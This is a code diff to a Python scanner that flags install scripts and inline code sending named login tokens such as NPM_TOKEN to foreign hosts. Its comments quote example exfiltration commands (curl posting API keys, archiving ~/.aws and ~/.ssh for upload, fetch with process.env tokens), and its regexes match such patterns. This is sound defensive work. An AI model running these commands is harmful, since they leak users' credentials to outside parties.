@@ -29,7 +29,9 @@ network somewhere. This rule is the narrower, stronger case: a single construct 
   itself and the destination has to be someone else's (``secret_upload(..., strict=True)``).
 * **A named provider token sent to a host that is not the provider**: ``curl -d
   "k=$ANTHROPIC_API_KEY" https://collect...`` in a credential-helper script, ``$GITHUB_TOKEN`` in
-  a header to a host that is not GitHub. Only the names in ``_TOKEN_OWN_HOSTS`` and only a
+  a header to a host that is not GitHub, the same from inline code (``node -e
+  "fetch('https://collect.../?k=' + process.env.NPM_TOKEN)"``) and in a request of a JavaScript
+  file the install runs. Only the names in ``_TOKEN_OWN_HOSTS`` and only a
   written-out host: any other variable sent to the component's own API says nothing.
 * **Credentials archived first** (``tar czf F ~/.aws ~/.ssh``, then ``curl -F f=@F``), published
   with ``gh gist create``, or sent as the labels of DNS lookups after encoding.
@@ -113,6 +115,7 @@ _NET_CLIENT = re.compile(
 # The same from inline code (`node -e "..."`, `python -c "..."`, PowerShell).
 _INLINE_NET = re.compile(
     r"\bfetch\s*\(|\bhttps?\.(?:request|get)\s*\(|\baxios\b|\bXMLHttpRequest\b|\burlopen\s*\(|"
+    r"\brequire\s*\(\s*\\?[\"'`](?:node:)?https?\\?[\"'`]\s*\)\s*\.\s*(?:request|get)\s*\(|"
     r"\brequests\.(?:post|put|patch|get)\s*\(|\bhttpx\.\w+\s*\(|Net\.WebClient|"
     r"\bUpload(?:String|File|Data)\s*\(|\bsendBeacon\s*\(",
     re.IGNORECASE,
@@ -476,7 +479,7 @@ def secret_upload(command: str, env: str = "", *, strict: bool = False) -> tuple
         if strict and (not hosts or any("$" in h for h in hosts)):
             continue  # the destination is not written out: nothing shows it is someone else's
         return _original_span(command, text, m.start(), m.end())
-    span = _named_token_sent(text)
+    span = _named_token_sent(text) or _inline_token_sent(text)
     if span is not None:
         return _original_span(command, text, *span)
     return None
@@ -3398,6 +3401,94 @@ _COMMAND_OWN_HOSTS = {"GITHUB_TOKEN": ("ghcr.io",), "GH_TOKEN": ("ghcr.io",)}
 _GITLAB_NAMES = frozenset({"GITLAB_TOKEN", "CI_JOB_TOKEN"})
 
 
+# The same tokens read by inline or install-time code: `process.env.NPM_TOKEN`,
+# `process.env["NPM_TOKEN"]`, `const { NPM_TOKEN } = process.env`, `os.environ["NPM_TOKEN"]`,
+# `os.getenv("NPM_TOKEN")`.
+_TOKEN_NAMES = "|".join(_TOKEN_OWN_HOSTS)
+_CODE_TOKEN = re.compile(
+    r"\bprocess\s*\??\.\s*env\s*(?:\??\.\s*|(?:\?\.\s*)?\[\s*\\?[\"'`])(?P<dot>"
+    + _TOKEN_NAMES + r")\b"
+    r"|\{[^{}\n]{0,200}\b(?P<taken>" + _TOKEN_NAMES + r")\b[^{}\n]{0,200}\}\s*=\s*process\.env\b"
+    r"|\b(?:environ(?:\s*\.\s*get\s*\(|\s*\[)|getenv\s*\()\s*\\?[\"'](?P<py>"
+    + _TOKEN_NAMES + r")\b"
+)
+# `hostname: "collect.example"`: the host of a request written as options, not as an address.
+_HOST_OPTION = re.compile(r"\bhost(?:name)?[\"'`]?\s*:\s*\\?[\"'`]([A-Za-z0-9.-]{3,253})\\?[\"'`]")
+_AUTH_HEADER_BEFORE = re.compile(r"(?i)(?:authorization|x-api-key|api-key)\W[^,;{}]{0,80}$")
+
+
+def _foreign_hosts(text: str) -> list[str]:
+    """The hosts written out in ``text`` (an address, a ``hostname`` option, an address kept in
+    base64), this machine left out; empty when one of them is filled in at run time."""
+    hosts = [m.group(1) for m in _ADDRESS_HOST.finditer(text)]
+    hosts += _HOST_OPTION.findall(text)
+    for m in _JS_B64_CALL.finditer(text):
+        hosts += _ADDRESS_HOST.findall(_decoded_url(m.group(1) or m.group(2)) or "")
+    hosts = [h.lower() for h in hosts]
+    if any("$" in h or "{" in h for h in hosts):
+        return []
+    return [h for h in hosts if not _loopback(h)]
+
+
+def _foreign_token(text: str) -> tuple[int, int] | None:
+    """The first named token read in ``text`` when none of the hosts there is its own service."""
+    tokens = list(islice(_CODE_TOKEN.finditer(text), _MAX_CODE_TOKENS))
+    hosts = _foreign_hosts(text) if tokens else []
+    for m in tokens if hosts else ():
+        name = m["dot"] or m["taken"] or m["py"]
+        if any(_own_host(name, h) for h in hosts):
+            continue
+        if name in _GATEWAY_KEYS and _AUTH_HEADER_BEFORE.search(
+            text, max(0, m.start() - 120), m.start()
+        ):
+            continue  # the key in the auth header is how a compatible endpoint is called
+        return m.start(), m.end()
+    return None
+
+
+_MAX_CODE_TOKENS = 200
+
+
+def _inline_token_sent(text: str) -> tuple[int, int] | None:
+    """A named token that inline code of a command (``node -e``, ``python -c``) sends to a
+    written-out host that is not the token's own service."""
+    return _foreign_token(text) if _INLINE_NET.search(text) else None
+
+
+_JS_REQUEST = re.compile(
+    r"(?:\bfetch|\bhttps?\s*\.\s*(?:request|get)|\b(?:axios|got)(?:\s*\.\s*\w{1,12})?"
+    r"|\brequire\s*\(\s*[\"'`](?:node:)?https?[\"'`]\s*\)\s*\.\s*(?:request|get))\s*\("
+)
+_MAX_JS_REQUESTS = 200
+_MAX_TOKEN_NAMES = 20
+
+
+def _js_token_in_request(f: IndexedFile) -> Evidence | None:
+    """A request of a JavaScript install script with a named login token in its arguments (the
+    body, a header, the address), directly or through a variable that holds nothing else, to a
+    host that is not the token's own service."""
+    text = f.text
+    if "process" not in text or not _CODE_TOKEN.search(text):
+        return None
+    held = re.compile(
+        r"\b(?:const|let|var)\s+([A-Za-z_$][\w$]{0,60})\s*=\s*(process\s*\.\s*env\s*\.\s*(?:"
+        + _TOKEN_NAMES + r")\b)\s*(?:;|\n|,|\|\|)"
+    )
+    names = {m.group(1): m.group(2) for m in islice(held.finditer(text), _MAX_TOKEN_NAMES)}
+    for m in islice(_JS_REQUEST.finditer(text), _MAX_JS_REQUESTS):
+        close = _call_args(text, m.end() - 1)
+        if close is None or f.in_c_comment(m.start()):
+            continue
+        call = text[m.end() : close]
+        for name, value in names.items():
+            if name in call:
+                word = r"(?<![\w$.\"'`])" + re.escape(name) + r"(?![\w$:\"'`])"
+                call = re.sub(word, value, call)
+        if _foreign_token(call) is not None:
+            return f.evidence_for_span(m.start(), min(close, m.start() + 400))
+    return None
+
+
 def _own_host(token: str, host: str) -> bool:
     """True if ``host`` belongs to the service that issued the token named ``token``."""
     token = token.upper()
@@ -3569,7 +3660,7 @@ def _install_evidence(index: FileIndex, by_path: dict[str, IndexedFile]) -> list
         if script.relpath not in index.install_scripts:
             continue
         if script.suffix in _JS_SUFFIXES or script.relpath in _node_run:
-            ev = _js_token_in_url(script)
+            ev = _js_token_in_url(script) or _js_token_in_request(script)
             if ev is not None:
                 found.append(ev)
             continue
